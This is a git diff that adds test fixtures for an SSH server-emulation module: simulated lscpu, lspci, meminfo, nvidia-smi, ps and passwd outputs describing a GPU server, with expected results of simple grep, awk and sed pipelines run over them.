+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_3d.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_3d.txt
+new file mode 100644
+index 0000000..635b5cd
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_3d.txt
+@@ -0,0 +1,2 @@
++81:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB] (rev a1)
++c1:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB] (rev a1)
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_end.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_end.txt
+new file mode 100644
+index 0000000..f599e28
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_end.txt
+@@ -0,0 +1 @@
++10
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_fieldeq.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_fieldeq.txt
+new file mode 100644
+index 0000000..4833123
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_awk_fieldeq.txt
+@@ -0,0 +1 @@
++03:00.0 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+ (rev 02)
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_dev_sortu.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_dev_sortu.txt
+new file mode 100644
+index 0000000..cfe25ec
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_dev_sortu.txt
+@@ -0,0 +1,10 @@
++00:00.0
++00:01.0
++03:00.0
++03:00.1
++04:00.0
++05:00.0
++17:00.0
++17:00.1
++81:00.0
++c1:00.0
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_last_uniq_tr.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_last_uniq_tr.txt
+new file mode 100644
+index 0000000..4f0ff34
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_last_uniq_tr.txt
+@@ -0,0 +1,6 @@
++01
++02
++06
++52
++SAS38xx
++a1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_nvidia_dev.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_nvidia_dev.txt
+new file mode 100644
+index 0000000..80fd8df
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_nvidia_dev.txt
+@@ -0,0 +1,2 @@
++9
++10
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_code.exit b/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_code.exit
+new file mode 100644
+index 0000000..d00491f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_code.exit
+@@ -0,0 +1 @@
++1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_code.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_code.txt
+new file mode 100644
+index 0000000..e69de29
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_head.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_head.txt
+new file mode 100644
+index 0000000..c227083
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_radeon_head.txt
+@@ -0,0 +1 @@
++0
+\ No newline at end of file
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_d.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_d.txt
+new file mode 100644
+index 0000000..19de7a8
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_d.txt
+@@ -0,0 +1,8 @@
++00:00.0 Host bridge: Intel Corporation Ice Lake DMI3 Registers (rev 01)
++00:01.0 PCI bridge: Intel Corporation Ice Lake PCIe Root Port (rev 01)
++03:00.0 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+ (rev 02)
++03:00.1 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+ (rev 02)
++04:00.0 RAID bus controller: Broadcom / LSI MegaRAID 12GSAS/PCIe Secure SAS38xx
++05:00.0 Non-Volatile memory controller: Micron Technology Inc 7450 PRO NVMe SSD (rev 01)
++17:00.0 VGA compatible controller: ASPEED Technology, Inc. ASPEED Graphics Family (rev 52)
++17:00.1 USB controller: ASPEED Technology, Inc. AST1150 PCI-to-USB Bridge (rev 06)
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_rev.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_rev.txt
+new file mode 100644
+index 0000000..ddcccfa
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_sed_rev.txt
+@@ -0,0 +1,10 @@
++00:00.0 Host bridge: Intel Corporation Ice Lake DMI3 Registers
++00:01.0 PCI bridge: Intel Corporation Ice Lake PCIe Root Port
++03:00.0 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+
++03:00.1 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+
++04:00.0 RAID bus controller: Broadcom / LSI MegaRAID 12GSAS/PCIe Secure SAS38xx
++05:00.0 Non-Volatile memory controller: Micron Technology Inc 7450 PRO NVMe SSD
++17:00.0 VGA compatible controller: ASPEED Technology, Inc. ASPEED Graphics Family
++17:00.1 USB controller: ASPEED Technology, Inc. AST1150 PCI-to-USB Bridge
++81:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB]
++c1:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB]
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_tail_c.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_tail_c.txt
+new file mode 100644
+index 0000000..31db21e
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_tail_c.txt
+@@ -0,0 +1 @@
++100 [A100 SXM4 80GB] (rev a1)
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_uniq_c.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_uniq_c.txt
+new file mode 100644
+index 0000000..b7a3a7a
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_uniq_c.txt
+@@ -0,0 +1,7 @@
++      2 00
++      2 03
++      1 04
++      1 05
++      2 17
++      1 81
++      1 c1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_vga.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_vga.txt
+new file mode 100644
+index 0000000..16019f0
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_vga.txt
+@@ -0,0 +1 @@
++17:00.0 VGA compatible controller: ASPEED Technology, Inc. ASPEED Graphics Family (rev 52)
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lspci_xargs_echo.txt b/internal/protocols/strategies/SSH/testdata/exp/lspci_xargs_echo.txt
+new file mode 100644
+index 0000000..64e8710
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lspci_xargs_echo.txt
+@@ -0,0 +1 @@
++00:00.0 00:01.0 03:00.0 03:00.1 04:00.0 05:00.0 17:00.0 17:00.1 81:00.0 c1:00.0
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/meminfo_e_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/meminfo_e_awk.txt
+new file mode 100644
+index 0000000..f58100d
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/meminfo_e_awk.txt
+@@ -0,0 +1,3 @@
++MemTotal: 264241152
++MemFree: 201331712
++MemAvailable: 243089408
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/meminfo_head_tail.txt b/internal/protocols/strategies/SSH/testdata/exp/meminfo_head_tail.txt
+new file mode 100644
+index 0000000..accf79b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/meminfo_head_tail.txt
+@@ -0,0 +1,2 @@
++Buffers:         1568768 kB
++Cached:         30408704 kB
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/meminfo_sed_kb.txt b/internal/protocols/strategies/SSH/testdata/exp/meminfo_sed_kb.txt
+new file mode 100644
+index 0000000..a62d32d
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/meminfo_sed_kb.txt
+@@ -0,0 +1,3 @@
++MemTotal:       264241152 
++MemFree:        201331712 
++MemAvailable:   243089408 
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/meminfo_total_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/meminfo_total_awk.txt
+new file mode 100644
+index 0000000..9fd4300
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/meminfo_total_awk.txt
+@@ -0,0 +1 @@
++264241152
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/meminfo_tr_lower.txt b/internal/protocols/strategies/SSH/testdata/exp/meminfo_tr_lower.txt
+new file mode 100644
+index 0000000..2542c92
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/meminfo_tr_lower.txt
+@@ -0,0 +1,3 @@
++memtotal:       264241152 kb
++memfree:        201331712 kb
++memavailable:   243089408 kb
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/nvq_ie_head.txt b/internal/protocols/strategies/SSH/testdata/exp/nvq_ie_head.txt
+new file mode 100644
+index 0000000..f1c2ac2
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/nvq_ie_head.txt
+@@ -0,0 +1,3 @@
++    Product Name                    : NVIDIA A100-SXM4-80GB
++    Product Brand                   : NVIDIA
++    Product Architecture          : Ampere
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/nvq_product.txt b/internal/protocols/strategies/SSH/testdata/exp/nvq_product.txt
+new file mode 100644
+index 0000000..44b93ab
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/nvq_product.txt
+@@ -0,0 +1,2 @@
++    Product Name                    : NVIDIA A100-SXM4-80GB
++    Product Name                    : NVIDIA A100-SXM4-80GB
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/passwd_shell_c.txt b/internal/protocols/strategies/SSH/testdata/exp/passwd_shell_c.txt
+new file mode 100644
+index 0000000..1e8b314
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/passwd_shell_c.txt
+@@ -0,0 +1 @@
++6
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/passwd_user_sort.txt b/internal/protocols/strategies/SSH/testdata/exp/passwd_user_sort.txt
+new file mode 100644
+index 0000000..5d5feb2
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/passwd_user_sort.txt
+@@ -0,0 +1,5 @@
++accounting
++admin
++backup
++bin
++daemon
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/psaux_grepv_head_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/psaux_grepv_head_awk.txt
+new file mode 100644
+index 0000000..a150601
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/psaux_grepv_head_awk.txt
+@@ -0,0 +1,4 @@
++/sbin/init
++[kthreadd]
++[rcu_gp]
++[rcu_par_gp]
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/psaux_nr_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/psaux_nr_awk.txt
+new file mode 100644
+index 0000000..01e79c3
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/psaux_nr_awk.txt
+@@ -0,0 +1,3 @@
++1
++2
++3
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/psaux_ohe_uniqc.txt b/internal/protocols/strategies/SSH/testdata/exp/psaux_ohe_uniqc.txt
+new file mode 100644
+index 0000000..07d6a2b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/psaux_ohe_uniqc.txt
+@@ -0,0 +1 @@
++     12 root
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/psaux_sort_n.txt b/internal/protocols/strategies/SSH/testdata/exp/psaux_sort_n.txt
+new file mode 100644
+index 0000000..f8c5dac
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/psaux_sort_n.txt
+@@ -0,0 +1,3 @@
++USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
++root          1  0.0  0.0  169456  13240 ?       Ss  Nov02     0:12 /sbin/init
++root          2  0.0  0.0       0      0 ?       S   Nov02     0:00 [kthreadd]
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/psaux_wc.txt b/internal/protocols/strategies/SSH/testdata/exp/psaux_wc.txt
+new file mode 100644
+index 0000000..b1bd38b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/psaux_wc.txt
+@@ -0,0 +1 @@
++13
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/uptime_awk_printf.txt b/internal/protocols/strategies/SSH/testdata/exp/uptime_awk_printf.txt
+new file mode 100644
+index 0000000..2573a59
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/uptime_awk_printf.txt
+@@ -0,0 +1 @@
++15:04:05
+\ No newline at end of file
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/uptime_ohe.txt b/internal/protocols/strategies/SSH/testdata/exp/uptime_ohe.txt
+new file mode 100644
+index 0000000..3570a06
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/uptime_ohe.txt
+@@ -0,0 +1 @@
++up 47 days
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/uptime_trs_cut.txt b/internal/protocols/strategies/SSH/testdata/exp/uptime_trs_cut.txt
+new file mode 100644
+index 0000000..29f7d68
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/uptime_trs_cut.txt
+@@ -0,0 +1 @@
++15:04:05 up 47
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/uptime_up_sed_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/uptime_up_sed_awk.txt
+new file mode 100644
+index 0000000..09bf064
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/uptime_up_sed_awk.txt
+@@ -0,0 +1 @@
++47 days
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/uptime_wc_l.txt b/internal/protocols/strategies/SSH/testdata/exp/uptime_wc_l.txt
+new file mode 100644
+index 0000000..d00491f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/uptime_wc_l.txt
+@@ -0,0 +1 @@
++1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/w_tail_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/w_tail_awk.txt
+new file mode 100644
+index 0000000..da4ecbc
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/w_tail_awk.txt
+@@ -0,0 +1,2 @@
++admin 10.20.6.41
++root 203.0.113.7
+diff --git a/internal/protocols/strategies/SSH/testdata/free_m.txt b/internal/protocols/strategies/SSH/testdata/free_m.txt
+new file mode 100644
+index 0000000..b14a3a8
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/free_m.txt
+@@ -0,0 +1,3 @@
++               total        used        free      shared  buff/cache   available
++Mem:          258048       57344      196613         402       31228      237392
++Swap:          8192           0        8192
+diff --git a/internal/protocols/strategies/SSH/testdata/lscpu.txt b/internal/protocols/strategies/SSH/testdata/lscpu.txt
+new file mode 100644
+index 0000000..1c6e72d
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/lscpu.txt
+@@ -0,0 +1,43 @@
++Architecture:            x86_64
++  CPU op-mode(s):        32-bit, 64-bit
++  Address sizes:         46 bits physical, 48 bits virtual
++  Byte Order:            Little Endian
++CPU(s):                  64
++  On-line CPU(s) list:   0-63
++Vendor ID:               GenuineIntel
++  Model name:            Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++    CPU family:          6
++    Model:               106
++    Thread(s) per core:  2
++    Core(s) per socket:  16
++    Socket(s):           2
++    Stepping:            6
++    CPU max MHz:         3900.0000
++    CPU min MHz:         800.0000
++    BogoMIPS:            5800.00
++    Flags:               fpu vme de pse tsc msr pae mce cx8 apic sep mtrr pge mca cmov pat pse36 clflush dts acpi mmx fxsr sse sse2 ss ht tm pbe syscall nx pdpe1gb rdtscp lm constant_tsc art arch_perfmon pebs bts rep_good nopl xtopology nonstop_tsc cpuid aperfmperf pni pclmulqdq dtes64 monitor ds_cpl vmx smx est tm2 ssse3 sdbg fma cx16 xtpr pdcm pcid dca sse4_1 sse4_2 x2apic movbe popcnt tsc_deadline_timer aes xsave avx f16c rdrand lahf_lm abm 3dnowprefetch cpuid_fault epb cat_l2 cdp_l2 ssbd ibrs ibpb stibp ibrs_enhanced tpr_shadow vnmi flexpriority ept vpid ept_ad fsgsbase tsc_adjust bmi1 avx2 smep bmi2 erms invpcid cqm rdt_a avx512f avx512dq rdseed adx smap avx512ifma clflushopt clwb intel_pt avx512cd sha_ni avx512bw avx512vl xsaveopt xsavec xgetbv1 xsaves cqm_llc cqm_occup_llc cqm_mbm_total cqm_mbm_local split_lock_detect wbnoinvd dtherm ida arat pln pts hwp hwp_act_window hwp_epp hwp_pkg_req avx512vbmi umip pku ospke avx512_vbmi2 gfni vaes vpclmulqdq avx512_vnni avx512_bitalg tme avx512_vpopcntdq la57 rdpid bus_lock_detect cldemote movdiri movdir64b enqcmd fsrm md_clear serialize tsxldtrk pconfig arch_lbr amx_bf16 avx512_fp16 amx_tile amx_int8 flush_l1d arch_capabilities
++Virtualization features:
++  Virtualization:        VT-x
++Caches (sum of all):
++  L1d:                   1.5 MiB (32 instances)
++  L1i:                   1 MiB (32 instances)
++  L2:                    40 MiB (32 instances)
++  L3:                    48 MiB (2 instances)
++NUMA:
++  NUMA node(s):          2
++  NUMA node0 CPU(s):     0-15,32-47
++  NUMA node1 CPU(s):     16-31,48-63
++Vulnerabilities:
++  Gather data sampling:  Not affected
++  Itlb multihit:         Not affected
++  L1tf:                  Not affected
++  Mds:                   Not affected
++  Meltdown:              Not affected
++  Mmio stale data:       Mitigation; Clear CPU buffers; SMT vulnerable
++  Retbleed:              Not affected
++  Spec rstack overflow:  Not affected
++  Spec store bypass:     Mitigation; Speculative Store Bypass disabled via prctl
++  Spectre v1:            Mitigation; usercopy/swapgs barriers and __user pointer sanitization
++  Spectre v2:            Mitigation; Enhanced / Automatic IBRS; IBPB conditional; RSB filling; PBRSB-eIBRS SW sequence; BHI SW loop, KVM SW loop
++  Srbds:                 Not affected
++  Tsx async abort:       Not affected
+diff --git a/internal/protocols/strategies/SSH/testdata/lspci.txt b/internal/protocols/strategies/SSH/testdata/lspci.txt
+new file mode 100644
+index 0000000..a7af0b0
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/lspci.txt
+@@ -0,0 +1,10 @@
++00:00.0 Host bridge: Intel Corporation Ice Lake DMI3 Registers (rev 01)
++00:01.0 PCI bridge: Intel Corporation Ice Lake PCIe Root Port (rev 01)
++03:00.0 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+ (rev 02)
++03:00.1 Ethernet controller: Intel Corporation Ethernet Controller X710 for 10GbE SFP+ (rev 02)
++04:00.0 RAID bus controller: Broadcom / LSI MegaRAID 12GSAS/PCIe Secure SAS38xx
++05:00.0 Non-Volatile memory controller: Micron Technology Inc 7450 PRO NVMe SSD (rev 01)
++17:00.0 VGA compatible controller: ASPEED Technology, Inc. ASPEED Graphics Family (rev 52)
++17:00.1 USB controller: ASPEED Technology, Inc. AST1150 PCI-to-USB Bridge (rev 06)
++81:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB] (rev a1)
++c1:00.0 3D controller: NVIDIA Corporation GA100 [A100 SXM4 80GB] (rev a1)
+diff --git a/internal/protocols/strategies/SSH/testdata/meminfo.txt b/internal/protocols/strategies/SSH/testdata/meminfo.txt
+new file mode 100644
+index 0000000..d1c6e6d
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/meminfo.txt
+@@ -0,0 +1,48 @@
++MemTotal:       264241152 kB
++MemFree:        201331712 kB
++MemAvailable:   243089408 kB
++Buffers:         1568768 kB
++Cached:         30408704 kB
++SwapCached:            0 kB
++Active:         41200640 kB
++Inactive:       28901376 kB
++Active(anon):   27684352 kB
++Inactive(anon):  4124672 kB
++Active(file):   13516288 kB
++Inactive(file): 24776704 kB
++Unevictable:       27648 kB
++Mlocked:           27648 kB
++SwapTotal:       8388608 kB
++SwapFree:        8388608 kB
++Dirty:              1024 kB
++Writeback:             0 kB
++AnonPages:      31122432 kB
++Mapped:           788480 kB
++Shmem:            412672 kB
++KReclaimable:    3112192 kB
++Slab:            4124672 kB
++SReclaimable:    3112192 kB
++SUnreclaim:      1012480 kB
++KernelStack:       24576 kB
++PageTables:        98304 kB
++CommitLimit:    140406784 kB
++Committed_AS:   41246720 kB
++VmallocTotal:   34359738367 kB
++VmallocUsed:      131072 kB
++VmallocChunk:          0 kB
++Percpu:           110592 kB
++HardwareCorrupted:     0 kB
++AnonHugePages:         0 kB
++ShmemHugePages:        0 kB
++ShmemPmdMapped:        0 kB
++FileHugePages:         0 kB
++FilePmdMapped:         0 kB
++HugePages_Total:       0
++HugePages_Free:        0
++HugePages_Rsvd:        0
++HugePages_Surp:        0
++Hugepagesize:       2048 kB
++Hugetlb:               0 kB
++DirectMap4k:     1048576 kB
++DirectMap2M:    33030144 kB
++DirectMap1G:    234881024 kB
+diff --git a/internal/protocols/strategies/SSH/testdata/nvq.txt b/internal/protocols/strategies/SSH/testdata/nvq.txt
+new file mode 100644
+index 0000000..06378b0
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/nvq.txt
+@@ -0,0 +1,95 @@
++==============NVSMI LOG==============
++
++Timestamp                                 : {{now_nz}}
++Driver Version                            : 535.129.03
++CUDA Version                              : 12.2
++
++Attached GPUs                             : 2
++
++GPU 00000000:81:00.0
++    Product Name                    : NVIDIA A100-SXM4-80GB
++    Product Brand                   : NVIDIA
++    Product Architecture          : Ampere
++    Display Mode                    : Disabled
++    Display Active                  : Disabled
++    Persistence Mode                : Enabled
++    Addressing Mode                 : None
++    Bus Id                          : 00000000:81:00.0
++    PCI Device Id                   : 0x20B010DE
++    PCI Sub System Id               : 0x144F10DE
++    GPU UUID                        : GPU-5f8e2b1c-93d4-4a7b-c812-9e0a54d21b03
++    Serial Number                   : 1647423011428
++    VBIOS Version                   : 92.00.45.00.03
++    Driver Model
++        Current                           : N/A
++        Pending                         : N/A
++    GPU Operation Mode
++        Current                           : N/A
++        Pending                         : N/A
++    GPU Virtualization Mode
++        Virtualization Mode             : None
++        Host VGPU Mode                  : N/A
++    NVIDIA Driver Version           : 535.129.03
++    FB Memory Usage
++        Total                             : 81920 MiB
++        Used                              : 0 MiB
++        Free                              : 81920 MiB
++    BAR1 Memory Usage
++        Total                             : 131072 MiB
++        Used                              : 1 MiB
++        Free                              : 131071 MiB
++    GPU Current Temp                  : 29 C
++    GPU Shutdown Temp                 : 98 C
++    Power Readings
++        Power Management                : Supported
++        Power Draw                      : 58.40 W
++        Power Limit                     : 400.00 W
++    GPU Utilization
++        Gpu                               : 0 %
++        Memory                            : 0 %
++        Encoder                           : 0 %
++        Decoder                           : 0 %
++
++GPU 00000000:C1:00.0
++    Product Name                    : NVIDIA A100-SXM4-80GB
++    Product Brand                   : NVIDIA
++    Product Architecture          : Ampere
++    Display Mode                    : Disabled
++    Display Active                  : Disabled
++    Persistence Mode                : Enabled
++    Addressing Mode                 : None
++    Bus Id                          : 00000000:C1:00.0
++    PCI Device Id                   : 0x20B010DE
++    PCI Sub System Id               : 0x144F10DE
++    GPU UUID                        : GPU-b02d7e51-40c8-49f1-a376-5c9d0f3e8a71
++    Serial Number                   : 1647423011379
++    VBIOS Version                   : 92.00.45.00.03
++    Driver Model
++        Current                           : N/A
++        Pending                         : N/A
++    GPU Operation Mode
++        Current                           : N/A
++        Pending                         : N/A
++    GPU Virtualization Mode
++        Virtualization Mode             : None
++        Host VGPU Mode                  : N/A
++    NVIDIA Driver Version           : 535.129.03
++    FB Memory Usage
++        Total                             : 81920 MiB
++        Used                              : 0 MiB
++        Free                              : 81920 MiB
++    BAR1 Memory Usage
++        Total                             : 131072 MiB
++        Used                              : 1 MiB
++        Free                              : 131071 MiB
++    GPU Current Temp                  : 28 C
++    GPU Shutdown Temp                 : 98 C
++    Power Readings
++        Power Management                : Supported
++        Power Draw                      : 61.22 W
++        Power Limit                     : 400.00 W
++    GPU Utilization
++        Gpu                               : 0 %
++        Memory                            : 0 %
++        Encoder                           : 0 %
++        Decoder                           : 0 %
+diff --git a/internal/protocols/strategies/SSH/testdata/passwd.txt b/internal/protocols/strategies/SSH/testdata/passwd.txt
+new file mode 100644
+index 0000000..61b2cf6
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/passwd.txt
+@@ -0,0 +1,33 @@
++root:x:0:0:root:/root:/bin/bash
++daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
++bin:x:2:2:bin:/bin:/usr/sbin/nologin
++sys:x:3:3:sys:/dev:/usr/sbin/nologin
++sync:x:4:65534:sync:/bin:/bin/sync
++games:x:5:60:games:/usr/games:/usr/sbin/nologin
++man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
++lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
++mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
++news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
++uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
++proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
++www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
++backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
++list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
++irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
++gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
++nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
++systemd-network:x:100:102:systemd Network Management,,,:/run/systemd:/usr/sbin/nologin
++systemd-resolve:x:101:103:systemd Resolver,,,:/run/systemd:/usr/sbin/nologin
++systemd-timesync:x:102:104:systemd Time Synchronization,,,:/run/systemd:/usr/sbin/nologin
++messagebus:x:103:105::/nonexistent:/usr/sbin/nologin
++syslog:x:104:110::/home/syslog:/usr/sbin/nologin
++uuidd:x:105:112::/run/uuidd:/usr/sbin/nologin
++tcpdump:x:106:113::/nonexistent:/usr/sbin/nologin
++sshd:x:107:65534::/run/sshd:/usr/sbin/nologin
++landscape:x:108:115::/var/lib/landscape:/usr/sbin/nologin
++pollinate:x:109:1::/var/cache/pollinate:/bin/false
++postgres:x:110:116:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash
++admin:x:1000:1000:Office admin,,,:/home/admin:/bin/bash
++accounting:x:1001:1001:Accounting user,,,:/home/accounting:/bin/bash
++ollama:x:111:118:Ollama service,,,:/var/lib/ollama:/usr/sbin/nologin
++qdrant:x:112:119:Qdrant service,,,:/var/lib/qdrant:/usr/sbin/nologin
+diff --git a/internal/protocols/strategies/SSH/testdata/psaux.txt b/internal/protocols/strategies/SSH/testdata/psaux.txt
+new file mode 100644
+index 0000000..230d3c2
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/psaux.txt
+@@ -0,0 +1,13 @@
++USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
++root          1  0.0  0.0  169456  13240 ?       Ss  Nov02     0:12 /sbin/init
++root          2  0.0  0.0       0      0 ?       S   Nov02     0:00 [kthreadd]
++root          3  0.0  0.0       0      0 ?       I<  Nov02     0:00 [rcu_gp]
++root          4  0.0  0.0       0      0 ?       I<  Nov02     0:00 [rcu_par_gp]
++root          5  0.0  0.0       0      0 ?       I<  Nov02     0:00 [netns]
++root          6  0.0  0.0       0      0 ?       I<  Nov02     0:00 [mm_percpu_wq]
++root         10  0.0  0.0       0      0 ?       I<  Nov02     0:00 [cpuhp/0]
++root         11  0.0  0.0       0      0 ?       S   Nov02     0:00 [migration/0]
++root         12  0.0  0.0       0      0 ?       S   Nov02     0:00 [ksoftirqd/0]
++root         13  0.0  0.0       0      0 ?       I<  Nov02     0:00 [idle_inject/0]
++root         14  0.0  0.0       0      0 ?       I<  Nov02     0:00 [kworker/0:0H]
++root         15  0.0  0.0       0      0 ?       I<  Nov02     0:00 [cpuhp/1]
+diff --git a/internal/protocols/strategies/SSH/testdata/specs.txt b/internal/protocols/strategies/SSH/testdata/specs.txt
+new file mode 100644
+index 0000000..295e30f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/specs.txt
+@@ -0,0 +1,48 @@
++# name|fixture|pipeline — the fixture file stands in for the pipeline's first
++# command (e.g. `lspci | egrep VGA …` is run as `cat lspci.txt | egrep VGA …`).
++# Expected outputs are produced by real ubuntu:22.04 tools, never by hand.
++lscpu_model_cut|lscpu.txt|egrep "Model name:" | cut -d ' ' -f 14-
++lscpu_grep_w_sock|lscpu.txt|grep -w 'Socket(s)' | awk '{print $NF}'
++lscpu_numa_cut|lscpu.txt|grep -i numa | cut -d: -f2 | tr -d ' ' | head -2
++lscpu_grep_m_vendor|lscpu.txt|grep -m 2 'Vendor'
++lspci_vga|lspci.txt|egrep VGA
++lspci_3d|lspci.txt|grep 3D
++lspci_radeon_head|lspci.txt|egrep VGA | grep Radeon | wc -l | head -c 1
++lspci_radeon_code|lspci.txt|grep Radeon
++lspci_dev_sortu|lspci.txt|awk '{print $1}' | sort -u
++lspci_uniq_c|lspci.txt|cut -d: -f1 | sort | uniq -c
++lspci_nvidia_dev|lspci.txt|grep -in nvidia | cut -d: -f1
++lspci_sed_rev|lspci.txt|sed 's/ (rev .*)//'
